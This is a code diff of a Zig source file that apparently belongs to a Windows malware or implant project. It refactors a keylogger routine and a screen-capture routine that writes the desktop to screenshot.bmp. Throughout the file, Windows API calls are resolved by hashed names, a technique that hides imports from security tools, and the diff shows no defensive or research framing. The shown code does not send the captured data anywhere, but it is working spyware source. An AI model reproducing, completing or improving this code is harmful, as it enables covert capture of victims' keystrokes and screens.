@@ -1,20 +1,15 @@
 const std = @import("std");
-const root = @import("../root.zig");
-const syscalls = root.core.syscalls;
-const dbg = root.common.dbg;
-const windows = root.common.windows;
-
-// Constants for Screen Capture
-const SRCCOPY: u32 = 0x00CC0020;
-const BI_RGB: u32 = 0;
-const DIB_RGB_COLORS: u32 = 0;
+const common = @import("../common.zig");
+const resolver = @import("../api/resolver.zig");
+const syscalls = @import("syscalls.zig");
+const defs = @import("../definitions/definitions.zig");
+const dbg = common.dbg;
 
 pub fn startKeylogger(allocator: std.mem.Allocator, duration_secs: u32) !void {
     var buffer = std.ArrayList(u8).empty;
     defer buffer.deinit(allocator);
 
-    const start_time = root.api.resolver.resolveAPI(root.api.resolver.H_KERNEL32, root.api.resolver.additiveHash("GetTickCount64"));
-    const pGetTickCount64: *const fn () callconv(root.common.WINAPI) u64 = @ptrCast(start_time orelse return error.MissingAPI);
+    const pGetTickCount64: defs.KERNEL32.G_TICK = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_GETTICKCOUNT64) orelse return error.MissingAPI);
     
     const start_tick = pGetTickCount64();
     const duration_ms = @as(u64, duration_secs) * 1000;
@@ -42,7 +37,7 @@ pub fn startKeylogger(allocator: std.mem.Allocator, duration_secs: u32) !void {
         }
         
         // Sleep to prevent high CPU
-        const pSleep: *const fn (u32) callconv(root.common.WINAPI) void = @ptrCast(root.api.resolver.resolveAPI(root.api.resolver.H_KERNEL32, root.api.resolver.additiveHash("Sleep")) orelse return error.MissingAPI);
+        const pSleep: *const fn (u32) callconv(common.WINAPI) void = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_SLEEP) orelse return error.MissingAPI);
         pSleep(10);
     }
 }
@@ -51,29 +46,29 @@ pub fn takeScreenshot() !void {
     dbg("Initiating Screen Capture...", .{});
 
     // 1. Resolve APIs
-    const hUser32 = root.api.resolver.H_USER32;
-    const hGdi32 = root.api.resolver.H_GDI32;
-    const hKernel32 = root.api.resolver.H_KERNEL32;
+    const hUser32 = defs.HASHES.H_USER32;
+    const hGdi32 = defs.HASHES.H_GDI32;
+    const hKernel32 = defs.HASHES.H_KERNEL32;
 
-    const pGetDesktopWindow: *const fn () callconv(root.common.WINAPI) windows.HWND = @ptrCast(root.api.resolver.resolveAPI(hUser32, root.api.resolver.additiveHash("GetDesktopWindow")) orelse return error.MissingAPI);
-    const pGetWindowDC: *const fn (?windows.HWND) callconv(root.common.WINAPI) ?root.common.HDC = @ptrCast(root.api.resolver.resolveAPI(hUser32, root.api.resolver.additiveHash("GetWindowDC")) orelse return error.MissingAPI);
-    const pGetSystemMetrics: *const fn (i32) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hUser32, root.api.resolver.additiveHash("GetSystemMetrics")) orelse return error.MissingAPI);
-    const pReleaseDC: *const fn (?windows.HWND, root.common.HDC) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hUser32, root.api.resolver.additiveHash("ReleaseDC")) orelse return error.MissingAPI);
+    const pGetDesktopWindow: defs.USER32.GET_DESKTOP_WINDOW = @ptrCast(resolver.resolveAPI(hUser32, defs.HASHES.H_GETDESKTOPWINDOW) orelse return error.MissingAPI);
+    const pGetWindowDC: defs.USER32.GET_WINDOW_DC = @ptrCast(resolver.resolveAPI(hUser32, defs.HASHES.additiveHash("GetWindowDC")) orelse return error.MissingAPI);
+    const pGetSystemMetrics: defs.USER32.GET_SYSTEM_METRICS = @ptrCast(resolver.resolveAPI(hUser32, defs.HASHES.H_GETSYSTEMMETRICS) orelse return error.MissingAPI);
+    const pReleaseDC: defs.USER32.RELEASE_DC = @ptrCast(resolver.resolveAPI(hUser32, defs.HASHES.additiveHash("ReleaseDC")) orelse return error.MissingAPI);
 
-    const pCreateCompatibleDC: *const fn (?root.common.HDC) callconv(root.common.WINAPI) ?root.common.HDC = @ptrCast(root.api.resolver.resolveAPI(hGdi32, root.api.resolver.additiveHash("CreateCompatibleDC")) orelse return error.MissingAPI);
-    const pCreateCompatibleBitmap: *const fn (root.common.HDC, i32, i32) callconv(root.common.WINAPI) ?root.common.HBITMAP = @ptrCast(root.api.resolver.resolveAPI(hGdi32, root.api.resolver.additiveHash("CreateCompatibleBitmap")) orelse return error.MissingAPI);
-    const pSelectObject: *const fn (root.common.HDC, root.common.HGDIOBJ) callconv(root.common.WINAPI) ?root.common.HGDIOBJ = @ptrCast(root.api.resolver.resolveAPI(hGdi32, root.api.resolver.additiveHash("SelectObject")) orelse return error.MissingAPI);
-    const pBitBlt: *const fn (root.common.HDC, i32, i32, i32, i32, root.common.HDC, i32, i32, u32) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hGdi32, root.api.resolver.additiveHash("BitBlt")) orelse return error.MissingAPI);
-    const pGetDIBits: *const fn (root.common.HDC, root.common.HBITMAP, u32, u32, ?*anyopaque, *root.api.defs.BITMAPINFO, u32) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hGdi32, root.api.resolver.additiveHash("GetDIBits")) orelse return error.MissingAPI);
-    const pDeleteDC: *const fn (root.common.HDC) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hGdi32, root.api.resolver.additiveHash("DeleteDC")) orelse return error.MissingAPI);
-    const pDeleteObject: *const fn (root.common.HGDIOBJ) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hGdi32, root.api.resolver.additiveHash("DeleteObject")) orelse return error.MissingAPI);
+    const pCreateCompatibleDC: defs.GDI32.CREATE_COMPATIBLE_DC = @ptrCast(resolver.resolveAPI(hGdi32, defs.HASHES.additiveHash("CreateCompatibleDC")) orelse return error.MissingAPI);
+    const pCreateCompatibleBitmap: defs.GDI32.CREATE_COMPATIBLE_BITMAP = @ptrCast(resolver.resolveAPI(hGdi32, defs.HASHES.additiveHash("CreateCompatibleBitmap")) orelse return error.MissingAPI);
+    const pSelectObject: defs.GDI32.SELECT_OBJECT = @ptrCast(resolver.resolveAPI(hGdi32, defs.HASHES.additiveHash("SelectObject")) orelse return error.MissingAPI);
+    const pBitBlt: defs.GDI32.BIT_BLT = @ptrCast(resolver.resolveAPI(hGdi32, defs.HASHES.additiveHash("BitBlt")) orelse return error.MissingAPI);
+    const pGetDIBits: defs.GDI32.GET_DIBITS = @ptrCast(resolver.resolveAPI(hGdi32, defs.HASHES.additiveHash("GetDIBits")) orelse return error.MissingAPI);
+    const pDeleteDC: defs.GDI32.DELETE_DC = @ptrCast(resolver.resolveAPI(hGdi32, defs.HASHES.additiveHash("DeleteDC")) orelse return error.MissingAPI);
+    const pDeleteObject: defs.GDI32.DELETE_OBJECT = @ptrCast(resolver.resolveAPI(hGdi32, defs.HASHES.additiveHash("DeleteObject")) orelse return error.MissingAPI);
 
-    const pCreateFileW: *const fn ([*:0]const u16, u32, u32, ?*anyopaque, u32, u32, ?windows.HANDLE) callconv(root.common.WINAPI) windows.HANDLE = @ptrCast(root.api.resolver.resolveAPI(hKernel32, root.api.resolver.additiveHash("CreateFileW")) orelse return error.MissingAPI);
-    const pWriteFile: *const fn (windows.HANDLE, ?*const anyopaque, u32, ?*u32, ?*anyopaque) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hKernel32, root.api.resolver.additiveHash("WriteFile")) orelse return error.MissingAPI);
-    const pCloseHandle: *const fn (windows.HANDLE) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hKernel32, root.api.resolver.additiveHash("CloseHandle")) orelse return error.MissingAPI);
-    const pHeapAlloc: *const fn (windows.HANDLE, u32, usize) callconv(root.common.WINAPI) ?*anyopaque = @ptrCast(root.api.resolver.resolveAPI(hKernel32, root.api.resolver.additiveHash("HeapAlloc")) orelse return error.MissingAPI);
-    const pHeapFree: *const fn (windows.HANDLE, u32, ?*anyopaque) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hKernel32, root.api.resolver.additiveHash("HeapFree")) orelse return error.MissingAPI);
-    const pGetProcessHeap: *const fn () callconv(root.common.WINAPI) windows.HANDLE = @ptrCast(root.api.resolver.resolveAPI(hKernel32, root.api.resolver.additiveHash("GetProcessHeap")) orelse return error.MissingAPI);
+    const pCreateFileW: defs.KERNEL32.CREATE_FILE = @ptrCast(resolver.resolveAPI(hKernel32, defs.HASHES.H_CREATEFILEW) orelse return error.MissingAPI);
+    const pWriteFile: defs.KERNEL32.WRITE_FILE = @ptrCast(resolver.resolveAPI(hKernel32, defs.HASHES.H_WRITEFILE) orelse return error.MissingAPI);
+    const pCloseHandle: defs.KERNEL32.C_HANDLE = @ptrCast(resolver.resolveAPI(hKernel32, defs.HASHES.H_CLOSEHANDLE) orelse return error.MissingAPI);
+    const pHeapAlloc: defs.KERNEL32.H_ALLOC = @ptrCast(resolver.resolveAPI(hKernel32, defs.HASHES.H_HEAPALLOC) orelse return error.MissingAPI);
+    const pHeapFree: defs.KERNEL32.H_FREE = @ptrCast(resolver.resolveAPI(hKernel32, defs.HASHES.additiveHash("HeapFree")) orelse return error.MissingAPI);
+    const pGetProcessHeap: defs.KERNEL32.G_PROC_HEAP = @ptrCast(resolver.resolveAPI(hKernel32, defs.HASHES.additiveHash("GetProcessHeap")) orelse return error.MissingAPI);
 
     // 2. Capture Screen
     const hDesktop = pGetDesktopWindow();
@@ -90,17 +85,17 @@ pub fn takeScreenshot() !void {
     defer _ = pDeleteObject(hbmScreen);
     
     _ = pSelectObject(hdcMemDC, hbmScreen);
-    _ = pBitBlt(hdcMemDC, 0, 0, nWidth, nHeight, hdcScreen, 0, 0, SRCCOPY);
+    _ = pBitBlt(hdcMemDC, 0, 0, nWidth, nHeight, hdcScreen, 0, 0, defs.SRCCOPY);
 
     // 3. Prepare Bitmap Headers
-    var bmi: root.api.defs.BITMAPINFO = undefined;
+    var bmi: defs.GDI32.BITMAPINFO = undefined;
     @memset(std.mem.asBytes(&bmi), 0);
-    bmi.bmiHeader.biSize = @sizeOf(root.api.defs.BITMAPINFOHEADER);
+    bmi.bmiHeader.biSize = @sizeOf(defs.GDI32.BITMAPINFOHEADER);
     bmi.bmiHeader.biWidth = nWidth;
     bmi.bmiHeader.biHeight = nHeight;
     bmi.bmiHeader.biPlanes = 1;
     bmi.bmiHeader.biBitCount = 24;
-    bmi.bmiHeader.biCompression = BI_RGB;
+    bmi.bmiHeader.biCompression = defs.BI_RGB;
 
     const scanline_bits = nWidth * 24 + 31;
     const aligned_scanline = @divTrunc(scanline_bits, 32) * 4;
@@ -110,7 +105,7 @@ pub fn takeScreenshot() !void {
     const pPixels = pHeapAlloc(hHeap, 0, dwBmpSize) orelse return error.OutOfMemory;
     defer _ = pHeapFree(hHeap, 0, pPixels);
 
-    _ = pGetDIBits(hdcMemDC, hbmScreen, 0, @intCast(nHeight), pPixels, &bmi, DIB_RGB_COLORS);
+    _ = pGetDIBits(hdcMemDC, hbmScreen, 0, @intCast(nHeight), pPixels, &bmi, defs.DIB_RGB_COLORS);
 
     // Manually serialize BITMAPFILEHEADER (14 bytes) to avoid any struct padding issues
     var bfh_bytes: [14]u8 = undefined;
@@ -134,7 +129,7 @@ pub fn takeScreenshot() !void {
     defer _ = pCloseHandle(hFile);
 
     _ = pWriteFile(hFile, &bfh_bytes, 14, null, null);
-    _ = pWriteFile(hFile, &bmi.bmiHeader, @sizeOf(root.api.defs.BITMAPINFOHEADER), null, null);
+    _ = pWriteFile(hFile, &bmi.bmiHeader, @sizeOf(defs.GDI32.BITMAPINFOHEADER), null, null);
     _ = pWriteFile(hFile, pPixels, @as(u32, @intCast(dwBmpSize)), null, null);
 
     dbg("Screen Capture saved to screenshot.bmp", .{});
